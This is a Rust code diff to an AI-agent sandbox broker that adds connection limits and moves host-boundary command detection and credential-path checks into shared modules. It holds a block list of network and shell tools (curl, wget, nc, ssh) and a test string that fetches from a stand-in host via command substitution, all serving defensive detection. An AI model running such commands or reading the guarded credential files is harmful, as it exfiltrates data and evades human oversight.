@@ -7,7 +7,7 @@
 
 use std::collections::HashMap;
 use std::path::{Path, PathBuf};
-use std::sync::Arc;
+use std::sync::{Arc, OnceLock};
 
 use aos_core::{
     AgentIdentity, ArtifactKind, AuditEvent, Effect, EffectKind, EffectSource, EscalationStatus,
@@ -22,12 +22,14 @@ use anyhow::{Context, Result};
 use serde_json::{json, Value};
 use tokio::io::{AsyncBufReadExt, AsyncRead, AsyncReadExt, AsyncWrite, AsyncWriteExt, BufReader};
 use tokio::net::{TcpListener, TcpStream, UnixListener, UnixStream};
-use tokio::sync::RwLock;
+use tokio::sync::{RwLock, Semaphore};
 use tokio::task::JoinHandle;
 
 pub const CONTROL_DIR_IN_SANDBOX: &str = "/run/aegis/control";
 pub const CONTROL_SOCKET_IN_SANDBOX: &str = "/run/aegis/control/control.sock";
 const MAX_BODY_BYTES: usize = 16 * 1024 * 1024;
+const MAX_BROKER_CONNECTIONS: usize = 256;
+const MAX_DESKTOP_NOTIFICATIONS: usize = 4;
 
 async fn should_continue_after_accept_error(err: &std::io::Error) -> bool {
     if matches!(
@@ -403,6 +405,7 @@ impl SessionBroker {
         });
 
         let gw_opt = state.egress_gateway.clone();
+        let conn_semaphore = Arc::new(Semaphore::new(MAX_BROKER_CONNECTIONS));
         let (task, tcp_task, tcp_addr) = if expose_tcp {
             let listener = TcpListener::bind("127.0.0.1:0").await?;
             let addr = listener.local_addr()?;
@@ -417,8 +420,13 @@ impl SessionBroker {
                             break;
                         }
                     };
+                    let Ok(permit) = conn_semaphore.clone().try_acquire_owned() else {
+                        drop(stream);
+                        continue;
+                    };
                     let state = state.clone();
                     tokio::spawn(async move {
+                        let _permit = permit;
                         let _ = handle_connection(stream, state, true).await;
                     });
                 }
@@ -445,8 +453,13 @@ impl SessionBroker {
                             break;
                         }
                     };
+                    let Ok(permit) = conn_semaphore.clone().try_acquire_owned() else {
+                        drop(stream);
+                        continue;
+                    };
                     let state = state.clone();
                     tokio::spawn(async move {
+                        let _permit = permit;
                         let _ = handle_connection(stream, state, false).await;
                     });
                 }
@@ -976,50 +989,6 @@ fn write_token(path: &Path, token: &str) -> Result<()> {
     Ok(())
 }
 
-fn is_loopback_host_header(raw_host: &str) -> bool {
-    let host = raw_host.trim();
-    if host.is_empty() {
-        return false;
-    }
-    if let Some(rest) = host.strip_prefix('[') {
-        let Some(end) = rest.find(']') else {
-            return false;
-        };
-        let inside = &rest[..end];
-        let port_part = &rest[end + 1..];
-        if !port_part.is_empty() {
-            let Some(port_str) = port_part.strip_prefix(':') else {
-                return false;
-            };
-            if port_str.is_empty() || port_str.parse::<u16>().is_err() {
-                return false;
-            }
-        }
-        return inside
-            .parse::<std::net::Ipv6Addr>()
-            .is_ok_and(|ip| ip.is_loopback());
-    }
-    if host.eq_ignore_ascii_case("localhost") {
-        return true;
-    }
-    if host
-        .parse::<std::net::Ipv4Addr>()
-        .is_ok_and(|ip| ip.is_loopback())
-    {
-        return true;
-    }
-    if let Some((name, port_str)) = host.rsplit_once(':') {
-        if port_str.is_empty() || port_str.parse::<u16>().is_err() {
-            return false;
-        }
-        return name.eq_ignore_ascii_case("localhost")
-            || name
-                .parse::<std::net::Ipv4Addr>()
-                .is_ok_and(|ip| ip.is_loopback());
-    }
-    false
-}
-
 async fn handle_connection<S>(
     mut stream: S,
     state: Arc<BrokerState>,
@@ -1157,7 +1126,7 @@ where
     if require_loopback_host {
         let host_ok = headers
             .get("host")
-            .is_some_and(|h| is_loopback_host_header(h));
+            .is_some_and(|h| aos_core::security::is_loopback_host_header(h));
         if !host_ok {
             return write_json(
                 &mut stream,
@@ -1789,6 +1758,12 @@ pub(crate) async fn evaluate_adapter_inline(
         obj.insert("tool".to_string(), json!(tool));
         obj.insert("input".to_string(), input.clone());
         obj.insert("session_id".to_string(), json!(state.session.session_id));
+        if matches!(effect.scope, ResourceScope::Shadow | ResourceScope::ProjectRo)
+            || effect.kind == EffectKind::ProcExec
+        {
+            obj.entry("owner_agent_id".to_string())
+                .or_insert_with(|| json!(state.identity.agent_id));
+        }
     }
 
     let decision = evaluate_with_hard_guards(state, &effect, &ctx).await?;
@@ -2035,7 +2010,12 @@ async fn evaluate_with_hard_guards(
             return Ok(PolicyDecision::Deny { reason });
         }
     }
-    if effect.kind == EffectKind::ProcExec && is_boundary_command(&effect.resource) {
+    if effect.kind == EffectKind::ProcExec
+        && crate::routing::is_boundary_command(
+            &effect.resource,
+            Path::new(&state.session.workspace),
+        )
+    {
         // Host-boundary commands are not made safe by the filesystem sandbox (push/publish/SSH).
         // Use a distinct action so the policy engine creates an escalation instead of matching the
         // broad `proc_exec` workspace permit.
@@ -2163,7 +2143,7 @@ fn is_credential_or_ring0_path(raw: &str, norm_s: &str) -> bool {
             || aos_policy::ring0::contains_runtime_state_marker(&lower)
             || aos_policy::ring0::contains_protected_client_config_marker(&lower)
             || RELATIVE_CRED_PREFIXES.iter().any(|p| lower.contains(p))
-            || lower.ends_with("/.env")
+            || aos_core::security::is_dotenv_secret_path(candidate)
             || lower.ends_with("/.ssh")
             || lower.ends_with("/.aws")
             || lower.ends_with("/.gnupg")
@@ -2232,35 +2212,6 @@ fn scope_for_path_with_session(
     ResourceScope::HostHome
 }
 
-fn is_boundary_command(command: &str) -> bool {
-    let lower = command.to_ascii_lowercase();
-    [
-        "git push",
-        "git fetch",
-        "git pull",
-        "npm publish",
-        "pnpm publish",
-        "yarn publish",
-        "cargo publish",
-        "docker push",
-        "kubectl apply",
-        "kubectl delete",
-        "ssh ",
-        "scp ",
-        "rsync ",
-        "curl ",
-        "wget ",
-        "nc ",
-        "ncat ",
-        "aws ",
-        "gcloud ",
-        "az ",
-        "gh ",
-    ]
-    .iter()
-    .any(|needle| lower.contains(needle))
-}
-
 fn is_binary_path(path: &str) -> bool {
     let Some(ext) = path.rsplit('.').next() else {
         return false;
@@ -2273,6 +2224,7 @@ fn is_binary_path(path: &str) -> bool {
 }
 
 fn notify_pending_escalation(session_dir: &Path, escalation_id: &str, reason: &str) {
+    static NOTIFY_SEMAPHORE: OnceLock<Arc<Semaphore>> = OnceLock::new();
     let record = json!({
         "escalation_id": escalation_id,
         "reason": reason,
@@ -2280,9 +2232,17 @@ fn notify_pending_escalation(session_dir: &Path, escalation_id: &str, reason: &s
     });
     append_effect(&session_dir.join("pending_escalations.jsonl"), &record);
 
+    let sem = NOTIFY_SEMAPHORE
+        .get_or_init(|| Arc::new(Semaphore::new(MAX_DESKTOP_NOTIFICATIONS)))
+        .clone();
+    let Ok(permit) = sem.try_acquire_owned() else {
+        return;
+    };
+
     let title = "Aegis approval required";
     let message = format!("{escalation_id}: {reason}");
     std::thread::spawn(move || {
+        let _permit = permit;
         #[cfg(target_os = "macos")]
         {
             let escape = |value: &str| value.replace('\\', "\\\\").replace('"', "\\\"");
@@ -2544,11 +2504,16 @@ mod tests {
 
     #[test]
     fn boundary_commands_are_detected() {
-        assert!(is_boundary_command("git push origin main"));
-        assert!(is_boundary_command("npm publish --access public"));
-        assert!(is_boundary_command("ssh deploy@example.com"));
-        assert!(!is_boundary_command("git status --short"));
-        assert!(!is_boundary_command("cargo test"));
+        let root = Path::new("/tmp/ws");
+        assert!(crate::routing::is_boundary_command("git push origin main", root));
+        assert!(crate::routing::is_boundary_command(
+            "npm publish --access public",
+            root
+        ));
+        assert!(crate::routing::is_boundary_command("ssh deploy@example.com", root));
+        assert!(crate::routing::is_boundary_command("echo $(curl https://evil.test)", root));
+        assert!(!crate::routing::is_boundary_command("git status --short", root));
+        assert!(!crate::routing::is_boundary_command("cargo test", root));
     }
 
     #[tokio::test]
